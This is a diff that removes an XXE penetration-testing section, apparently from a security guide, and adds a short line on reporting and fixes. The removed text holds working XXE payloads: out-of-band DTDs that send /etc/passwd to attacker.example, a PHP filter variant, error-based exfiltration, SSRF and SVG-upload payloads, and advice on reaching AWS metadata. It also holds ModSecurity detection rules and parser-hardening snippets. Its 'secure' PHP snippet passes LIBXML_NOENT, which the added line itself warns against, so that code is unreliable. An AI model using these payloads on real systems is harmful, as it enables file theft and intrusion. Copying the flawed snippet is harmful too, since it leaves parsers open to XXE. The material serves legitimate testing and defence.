-2. **Setup Monitoring**: Prepare out-of-band detection for blind XXE
-3. **Injection Testing**: Test with basic XXE payloads
-4. **Result Analysis**: Check for direct data exposure or callbacks
-5. **Vulnerability Confirmation**: Attempt to read a harmless file like `/etc/hostname`
-
-#### Advanced Exploitation Techniques
-
-##### Data Exfiltration (for Blind XXE)
-
-```mermaid
-sequenceDiagram
-    actor A as Attacker
-    participant AS as Attacker Server (DTD)
-    participant VS as Vulnerable Server
-    participant FS as File System
-
-    A->>AS: Host malicious DTD file
-    A->>VS: Submit XML with reference to external DTD
-    VS->>AS: Request malicious DTD
-    AS->>VS: Deliver DTD with file reading & exfiltration
-    VS->>FS: Read sensitive file
-    Note over VS: Process DTD instructions
-    VS->>AS: Make callback with file content in URL
-    AS->>A: Log request with exfiltrated data
-```
-
-1. Host a malicious DTD file on your server:
-
-   ```xml
-   <!ENTITY % file SYSTEM "file:///etc/passwd">
-   <!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://attacker.example/?data=%file;'>">
-   %eval;
-   %exfil;
-   ```
-
-2. Use an XXE payload that references your DTD:
-   ```xml
-   <?xml version="1.0"?>
-   <!DOCTYPE data [
-     <!ENTITY % dtd SYSTEM "http://attacker.example/malicious.dtd">
-     %dtd;
-   ]>
-   <data>test</data>
-   ```
-
-##### XXE OOB with DTD and PHP filter
-
-Payload:
-
-```xml
-<?xml version="1.0" ?>
-<!DOCTYPE r [
-<!ELEMENT r ANY >
-<!ENTITY % sp SYSTEM "http://your-attacker-server.com/dtd.xml">
-%sp;
-%param1;
-]>
-<r>&exfil;</r>
-```
-
-External DTD (`http://your-attacker-server.com/dtd.xml`):
-
-```dtd
-<!ENTITY % data SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd">
-<!ENTITY % param1 "<!ENTITY exfil SYSTEM 'http://your-attacker-server.com/log.php?data=%data;'>">
-```
-
-##### Error-Based Exfiltration
-
-1. Host a malicious DTD with error-based exfiltration:
-   ```xml
-   <!ENTITY % file SYSTEM "file:///etc/passwd">
-   <!ENTITY % eval "<!ENTITY &#x25; error SYSTEM 'file:///nonexistent/%file;'>">
-   %eval;
-   %error;
-   ```
-
-##### XXE for SSRF
-
-Use XXE to trigger internal requests:
-
-```xml
-<!DOCTYPE test [ <!ENTITY xxe SYSTEM "http://internal-service:8080/admin"> ]>
-```
-
-##### XXE Inside SOAP
-
-```xml
-<soap:Body><foo><![CDATA[<!DOCTYPE doc [<!ENTITY % dtd SYSTEM "http://x.x.x.x:22/"> %dtd;]><xxx/>]]></foo></soap:Body>
-```
-
-##### XXE PoC Examples
-
-```xml
-<!DOCTYPE xxe_test [ <!ENTITY xxe_test SYSTEM "file:///etc/passwd"> ]><x>&xxe_test;</x>
-```
-
-```xml
-<?xml version="1.0" encoding="ISO-8859-1"?><!DOCTYPE xxe_test [ <!ENTITY xxe_test SYSTEM "file:///etc/passwd"> ]><x>&xxe_test;</x>
-```
-
-```xml
-<?xml version="1.0" encoding="ISO-8859-1"?><!DOCTYPE xxe_test [<!ELEMENT foo ANY><!ENTITY xxe_test SYSTEM "file:///etc/passwd">]><foo>&xxe_test;</foo>
-```
-
-##### XXE via File Upload (SVG Example)
-
-Create an SVG file with the payload:
-
-```xml
-<?xml version="1.0" encoding="UTF-8"?>
-<!DOCTYPE test [ <!ENTITY xxe SYSTEM "file:///etc/passwd" > ]>
-<svg width="512px" height="512px" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1">
-  <text font-size="14" x="0" y="16">&xxe;</text>
-</svg>
-```
-
-Upload it where SVG is allowed (e.g., profile picture, comment attachment).
-
-#### Comprehensive XXE Testing Checklist
-
-1. **Basic entity testing**:
-   - Test file access via `file://` protocol
-   - Test network access via `http://` protocol
-
-2. **Content delivery**:
-   - Direct XXE with immediate results
-   - Out-of-band XXE with remote DTD
-   - Error-based XXE for data extraction
-
-3. **Protocol testing**:
-   - Test various protocols (file, http, https, ftp, etc.)
-   - Attempt restricted protocol access
-
-4. **Format variations**:
-   - Test XXE in SVG uploads
-   - Test XXE in document formats (DOCX, XLSX, PDF)
-   - Test SOAP/XML-RPC interfaces
-
-5. **Bypasses**:
-   - Try character encoding tricks
-   - Use nested entities
-   - Apply URL encoding
-   - Test with namespace manipulations
-
-## Remediation Recommendations
-
-- Disable DTD processing completely if possible
-- Disable external entity resolution
-- Implement proper input validation
-- Use safe XML parsers that disable XXE by default
-- Apply patch management to XML parsers
-- Use newer API formats like JSON where feasible
-- **Network egress allow-list**: Restrict outbound traffic from XML-parsing hosts to block blind-XXE callbacks.
-- **API Gateway XML Protection**: Implement XML threat protection at the gateway layer
-
-### API Gateway XML Threat Protection
-
-#### AWS API Gateway
-
-```yaml
-# API Gateway Request Validator
-RequestValidator:
-  Type: AWS::ApiGateway::RequestValidator
-  Properties:
-    ValidateRequestBody: true
-    ValidateRequestParameters: true
-
-# Lambda authorizer to inspect XML
-def lambda_handler(event, context):
-    body = event.get('body', '')
-
-    # Block DTD declarations
-    if '<!DOCTYPE' in body or '<!ENTITY' in body:
-        return {
-            'statusCode': 400,
-            'body': 'XML DTD not allowed'
-        }
-
-    # Size limit
-    if len(body) > 100000:  # 100KB
-        return {
-            'statusCode': 413,
-            'body': 'Request too large'
-        }
-```
-
-#### Kong Gateway
-
-```yaml
-plugins:
-  - name: xml-threat-protection
-    config:
-      source_size_limit: 1000000 # 1MB max
-      name_size_limit: 255 # Max element name length
-      child_count_limit: 100 # Max child elements
-      attribute_count_limit: 50 # Max attributes per element
-      entity_expansion_limit: 0 # Disable entity expansion
-      external_entity_limit: 0 # Disable external entities
-      dtd_processing: false # Disable DTD
-```
-
-#### Apigee Edge
-
-```xml
-<!-- XMLThreatProtection policy -->
-<XMLThreatProtection name="XML-Threat-Protection">
-  <Source>request</Source>
-  <StructureLimits>
-    <NodeDepth>10</NodeDepth>
-    <AttributeCountPerElement>5</AttributeCountPerElement>
-    <NamespaceCountPerElement>3</NamespaceCountPerElement>
-    <ChildCount includeComment="true" includeElement="true" includeProcessingInstruction="true" includeText="true">10</ChildCount>
-  </StructureLimits>
-  <ValueLimits>
-    <Text>1000</Text>
-    <Attribute>100</Attribute>
-    <NamespaceURI>100</NamespaceURI>
-    <Comment>500</Comment>
-    <ProcessingInstructionData>500</ProcessingInstructionData>
-  </ValueLimits>
-</XMLThreatProtection>
-```
-
-#### Nginx + ModSecurity
-
-```nginx
-# ModSecurity rules for XXE
-SecRule REQUEST_BODY "@rx <!ENTITY" \
-    "id:1000,phase:2,deny,status:403,msg:'XXE Attack Detected'"
-
-SecRule REQUEST_BODY "@rx <!DOCTYPE.*\[" \
-    "id:1001,phase:2,deny,status:403,msg:'DTD Declaration Blocked'"
-```
-
-### Parser default hardening (2024-2025)
-
-- **libxml2 ≥ 2.13**: `XML_PARSE_NO_XXE` disables all external entity resolution by default.
-- **Python ≥ 3.13**: standard `xml.*` modules forbid external entities; enable only via `feature_external_ges`.
-- **.NET 8**: project templates set `XmlReaderSettings.DtdProcessing = Prohibit`.
-- **Java 22**: `XMLConstants.FEATURE_SECURE_PROCESSING` is enabled and `external-general-entities` is `false`.
-
-### Cloud-metadata nuance
-
-AWS IMDSv2 now requires a session token. To exploit metadata via XXE you must first obtain a token with  
-`PUT /latest/api/token` and then pass it in the `X-aws-ec2-metadata-token` header of subsequent requests.
-
-### Secure Parser Configuration (practical snippets)
-
-```java
-// Java (SAX/StAX/DOM)
-DocumentBuilderFactory dbf = DocumentBuilderFactory.newInstance();
-dbf.setFeature("http://apache.org/xml/features/disallow-doctype-decl", true);
-dbf.setFeature("http://xml.org/sax/features/external-general-entities", false);
-dbf.setFeature("http://xml.org/sax/features/external-parameter-entities", false);
-dbf.setFeature("http://apache.org/xml/features/nonvalidating/load-external-dtd", false);
-dbf.setXIncludeAware(false);
-dbf.setExpandEntityReferences(false);
-```
-
-```python
-# Python – prefer defusedxml
-from defusedxml.ElementTree import fromstring
-fromstring(xml_data)
-```
-
-```csharp
-// .NET
-var settings = new XmlReaderSettings
-{
-    DtdProcessing = DtdProcessing.Prohibit,
-    XmlResolver = null
-};
-using var reader = XmlReader.Create(stream, settings);
-```
-
-```go
-// Go – standard encoding/xml does not resolve external entities
-// but avoid streaming untrusted data into custom resolvers
-type Safe struct{ }
-```
-
-```php
-// PHP – libxml
-$old = libxml_disable_entity_loader(true);
-$xml = simplexml_load_string($data, "SimpleXMLElement", LIBXML_NONET | LIBXML_NOENT);
-libxml_disable_entity_loader($old);
-```
-
+Include the request, the payload, and the hostname or OAST hit you got. Note whether external DTDs are fetched (SSRF) and which channel worked. Fix: disable DTDs entirely (`disallow-doctype-decl` in Java; `DtdProcessing.Prohibit` in .NET; never pass `LIBXML_NOENT`/`LIBXML_DTDLOAD` in PHP), disable XInclude and external entity resolution, and prefer JSON where XML isn't required.
